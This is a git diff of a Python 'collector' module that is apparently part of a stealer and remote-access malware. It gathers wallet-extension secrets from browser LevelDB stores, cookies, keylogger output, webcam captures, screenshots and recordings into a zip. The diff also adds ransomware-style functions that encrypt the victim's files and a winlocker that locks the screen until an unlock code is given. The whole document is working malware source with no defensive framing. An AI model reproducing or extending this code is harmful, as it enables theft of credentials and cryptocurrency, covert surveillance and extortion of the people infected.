@@ -13,9 +13,14 @@ from game_stealer import collect_games
 from screenshot import grab as grab_screen
 from webcam import grab as grab_webcam
 from keylogger import KeyLogger
+import snapshotter
+import recorder
+import file_locker
+import winlocker
 
 _state = {"running": True, "encrypt": False, "interval": 10, "topic": None, "last": None, "logs": []}
 _kl = KeyLogger()
+
 
 def set_running(v):
     _state["running"] = v
@@ -24,29 +29,46 @@ def set_running(v):
     else:
         _kl.stop()
 
-def set_encrypt(v): _state["encrypt"] = v
-def set_interval(v): _state["interval"] = max(1, int(v))
-def set_topic(v): _state["topic"] = v
-def clear_logs(): _state["logs"].clear()
+
+def set_encrypt(v):
+    _state["encrypt"] = v
+
+
+def set_interval(v):
+    _state["interval"] = max(1, int(v))
+
+
+def set_topic(v):
+    _state["topic"] = v
+
+
+def clear_logs():
+    _state["logs"].clear()
+
 
 def status() -> str:
     return (f"HWID: {hwid()}\nrunning: {_state['running']}\nencrypt: {_state['encrypt']}\n"
             f"interval: {_state['interval']} min\ntopic: {_state['topic']}\nlast: {_state['last']}\nlogs: {len(_state['logs'])}")
 
+
 def _run_parallel(funcs):
     res = {}
+
     def wrap(name, fn):
         try:
             res[name] = fn()
         except Exception as e:
             res[name] = {"error": str(e)}
+
     ts = [threading.Thread(target=wrap, args=(n, f)) for n, f in funcs]
-    for t in ts: t.start()
-    for t in ts: t.join()
+    for t in ts:
+        t.start()
+    for t in ts:
+        t.join()
     return res
 
+
 def _parse_all_wallets():
-    """парсит LevelDB расширений кошельков"""
     out = {}
     base_dirs = {
         "chrome": os.path.join(os.environ.get("LOCALAPPDATA", ""), "Google", "Chrome", "User Data"),
@@ -70,6 +92,7 @@ def _parse_all_wallets():
                 if secrets:
                     out[f"{bname}_{ext}"] = secrets
     return out
+
 
 def collect_all() -> bytes:
     funcs = [
@@ -104,12 +127,19 @@ def collect_all() -> bytes:
     res["webcam"] = grab_webcam()
     res["cookies_report"] = format_cookies_report(res.get("chromium", []))
 
+    res["shots"] = snapshotter.collect()
+    res["recs"] = recorder.collect()
+
     res["hwid"] = hwid()
     res["ts"] = now_ts()
     res["keylog"] = _kl.read().decode("utf-8", errors="ignore")
 
     files = {}
     for k, v in res.items():
+        if k in ("shots", "recs") and isinstance(v, dict):
+            for name, data in v.items():
+                files[f"{k}/{name}"] = data
+            continue
         if isinstance(v, bytes):
             files[f"{k}.bin"] = v
         else:
@@ -119,17 +149,19 @@ def collect_all() -> bytes:
                 files[f"{k}.txt"] = str(v).encode()
     _state["last"] = now_ts()
     return make_zip(files)
-# collector.py — в конец добавить
-import file_locker, winlocker
+
 
 def lock_files():
     return file_locker.encrypt_all()
 
+
 def unlock_files():
     return file_locker.decrypt_all()
 
+
 def start_winlocker():
     winlocker.lock()
+
 
 def check_lock_code(code: str) -> bool:
     return winlocker.check_code(code)
